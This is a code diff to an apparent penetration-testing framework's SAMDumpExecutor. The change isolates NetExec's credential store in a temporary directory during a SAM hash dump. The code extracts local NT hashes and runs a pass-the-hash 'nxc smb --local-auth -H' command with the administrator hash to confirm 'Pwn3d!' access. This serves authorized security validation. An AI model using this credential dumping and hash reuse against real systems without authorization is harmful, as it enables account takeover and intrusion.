@@ -2,7 +2,9 @@
 from __future__ import annotations
 
 import re
+import tempfile
 from dataclasses import replace
+from pathlib import Path
 
 from .. import proof, states
 from ..recommend import ParamSpec, ParamValue, values
@@ -82,10 +84,26 @@ class SAMDumpExecutor(ValidationExecutor):
         if argv is None:
             artifact["errors"].append("missing_auth")
             return artifact
-        result = ctx.runner.run(argv, env=dict(ctx.env) if ctx.env else None,
-                                timeout=ctx.config.tool_timeout_s)
-        clean = result.returncode == 0 and not result.error and not result.timed_out
-        records = parse_sam((result.stdout or "") + "\n" + (result.stderr or "")) if clean else {}
+        # NetExec writes SAM records and its credential database beneath NXC_PATH.
+        # Keep both tool calls private to this invocation. The runner must stop
+        # each child before returning, so cleanup follows completion or timeout.
+        output_dir = Path(ctx.output_dir)
+        output_dir.mkdir(parents=True, exist_ok=True)
+        with tempfile.TemporaryDirectory(prefix=".nxc-sam-", dir=output_dir) as nxc_path:
+            run_env = {**(ctx.env or {}), "NXC_PATH": nxc_path}
+            result = ctx.runner.run(
+                argv, env=run_env,
+                timeout=ctx.config.tool_timeout_s)
+            clean = result.returncode == 0 and not result.error and not result.timed_out
+            records = parse_sam((result.stdout or "") + "\n" + (result.stderr or "")) if clean else {}
+            admin = next(((name, hash_value) for name, (rid, hash_value) in records.items()
+                          if rid == 500), None)
+            auth = None
+            if admin:
+                name, nt_hash = admin
+                check = ["nxc", "smb", host, "--local-auth", "-u", name, "-H", nt_hash]
+                auth = ctx.runner.run(check, env=run_env,
+                                      timeout=ctx.config.tool_timeout_s)
         artifact["steps"].append(StepRecord(
             name="local_sam_read", ok=bool(records), argv_display=redact_argv(argv),
             returncode=result.returncode,
@@ -98,13 +116,9 @@ class SAMDumpExecutor(ValidationExecutor):
         for account, (rid, nt_hash) in sorted(records.items()):
             artifact["_reveal"].append(SecretReveal(
                 self.technique, "nt_hash", f"{local_realm}\\{account}", nt_hash))
-        admin = next(((name, hash_value) for name, (rid, hash_value) in records.items()
-                      if rid == 500), None)
         verified = False
-        if admin:
+        if admin and auth is not None:
             name, nt_hash = admin
-            check = ["nxc", "smb", host, "--local-auth", "-u", name, "-H", nt_hash]
-            auth = ctx.runner.run(check, timeout=ctx.config.tool_timeout_s)
             marker = re.compile(r"\[\+\].*?\\" + re.escape(name)
                                 + r"\b.*?\(Pwn3d!\)", re.I)
             verified = (auth.returncode == 0 and not auth.error and not auth.timed_out
